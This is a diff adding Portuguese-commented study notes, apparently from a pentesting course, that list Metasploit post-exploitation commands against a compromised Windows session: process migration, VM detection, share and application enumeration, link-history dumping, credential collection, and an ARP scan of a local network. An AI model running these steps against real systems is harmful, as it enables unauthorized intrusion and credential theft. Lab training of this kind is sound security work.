@@ -148,3 +148,44 @@ upload -h  # mostra os parametros para enviar os arquivos
 upload ./teste.txt C:/users/Maria/Documents   #envia para o arquivo teste.txt para a pasta Documents da
 #Usuária Maria caso você não estiver no diretório do arquivo passe o caminho de origem ou entre nele
 # valide na pasta Documents do host alvo 
+
+#Módulo de pós exploração
+# valide o Ip do host alvo, coloque a sessão atual em background
+background    #colocar atual em segundo plano
+use post/windows/migrate   # usa o modo gerenciamento de migração
+show options  # informa as opções de modulo de gerenciamento do migrate
+set session 1   # conecta com a session 1
+run # inicia a migração para outro pid de forma automática, o id será mostrado em Migrating into process xxxx
+sessions 1   #seleciona e se conectar com a session 1
+ps  # mostra os processos, indentifique o número para saber em qual processo ele está rodando
+background    #colocar atual em segundo plano
+use post/windows/gather/checkvm   #seleciona o modo de teste vm 
+set session 1  # aponta para a session 1
+run  # roda o módulo para conferir se o alvo é um host virtual ou não.
+use post/windows/gather/enum_shares   # seleciona o módulo de conferir compartilhamento
+set session 1
+exploit  
+use post/windows/gather/enum_applications  #seleciona o módulo de enumeração de aplicações rodadndo
+set session 1
+run
+use post/windows/gather/dumplinks  # seleciona o módulo de histórico do que foi acessado pelo host alvo
+set session 1
+run
+use post/windows/gather/credentials/credential_collector #seleciona o módulo de coletor de credenciais
+set session 1
+show options
+run  #   não rodou com o professor devido a migração de processo.
+use post/windows/gather/arp_scanner   #escaneador de arp
+set session 1
+set RHOSTS 192.168.0.0/24  #define a rede que será escaneada
+show options
+run    # inicia o escaneamento, o processo será demorado
+use post/multi/recon/local_exploit_suggester  #módulo de sugestão
+set session 1
+
+
+
+
+
+
+
